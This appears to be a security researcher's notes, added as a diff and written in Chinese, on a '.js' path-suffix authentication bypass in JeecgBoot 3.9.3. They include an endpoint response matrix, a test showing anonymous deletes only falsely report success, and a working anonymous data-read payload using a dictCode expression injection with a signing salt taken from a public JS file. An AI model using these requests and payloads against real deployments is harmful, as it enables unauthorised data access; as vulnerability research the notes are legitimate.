@@ -1,0 +1,30 @@
+# 判据矩阵（8 叶 × 基线/`.js`，零凭据，串行 2.9s）
+| 叶 | 方法 | 基线 | `.js` 变体 |
+|---|---|---|---|
+| /sys/dict/loadDictItem/{dictCode} | GET | 401/93B token为空 | 200/116B Sign签名校验失败 |
+| /sys/dict/getDictItems/{dictCode} | GET | 401/93B | 200/116B Sign签名校验失败 |
+| /sys/dict/getDictText/{dictCode}/{key} | GET | 401/93B | 200/126B 路径不存在（未映射） |
+| /sys/thirdLogin/getLoginUser/{token}/{thirdType}/{tenantId} | GET | 401/93B | 401/98B token非法无效 |
+| /sys/role/datarule/{permissionId}/{roleId} | GET | 401/93B | 200/108B 未找到权限配置信息 |
+| /sys/sysDepartPermission/datarule/{p}/{d} | GET | 401/93B | 200/108B 同 |
+| /sys/dict/back/{id} | PUT | 401/93B | 200/104B 操作成功! |
+| /sys/dict/deletePhysic/{id} | DELETE | 401/93B | 200/104B 删除成功! |
+
+# 「删除成功」是假成功（决定性证据）
+1. 认证（admin 角色会话）POST /sys/dict/add 建自造行 qa24357dict → id=2123499310704328705
+2. 零凭据 DELETE /sys/dict/deletePhysic/2123499310704328705.js → 200 {"message":"删除成功!"}
+3. 认证 GET /sys/dict/list?dictCode=qa24357dict → total=1，行仍在
+4. 分号变体 /2123499310704328705%3B.js → 400 Bad Request（path 回显 ...;.js）
+5. 认证 DELETE 同 id（无后缀）→ 真删除，复核 total=0（清理由此完成）
+源码：SysDictController#deletePhysic 无 @RequiresPermissions，deleteOneDictPhysically 真实物理删 dict+dictItem —— 即「缺权限注解 + 变量污染」叠加，只有把 id 原样送达才会真删。
+
+# 订正 KB jeecgboot-3.9.3-fillrule-executerulebycode-zero-cred-rule-ex
+- 认证 + 精确 ruleCode：PUT /sys/fillRule/executeRuleByCode/org_num_role {} → 200/87B result:["A09","1"]
+- 零凭据 .../org_num_role.js → 200/80B result:null
+⇒ 零凭据请求查 sys_fill_rule 时 rule_code="org_num_role.js"，查不到行 → 返回 null。Druid ExecuteCount 只能证明该 SELECT 执行、不能证明规则被求值。该「零凭据规则执行面」应降级为惰性；即便日后拿到 sys_fill_rule 写入口，也无法用同一通道触发（写入 row 的 rule_code 不可能同时等于被污染的 "x.js"）。
+
+# 唯一仍可利用的形状
+dictCode 型 DSL 变量可把后缀吸收为合法表达式：/sys/dict/loadDict/{table,text,code,1=1&&(@a.js:=1)&&@a.js} + X-Sign（salt 取自匿名可读 /js/signMd5Utils-*.js），可匿名读白名单三元组数据（上一轮已读到 sys_fill_rule 真行）。loadDictItem/getDictItems/loadDictOrderByValue 同族，需 X-Sign，未新增语义。
+
+# 何时会翻盘
+出现「路径变量不在最后一段」或「控制器忽略该变量」的 anon 后缀映射时，本旁路立刻变成真控制绕过。另观察到 @RequiresPermissions 对匿名主体未生效（/back 匿名进 handler），若与可原样送达的变量组合即为直接未授权写。
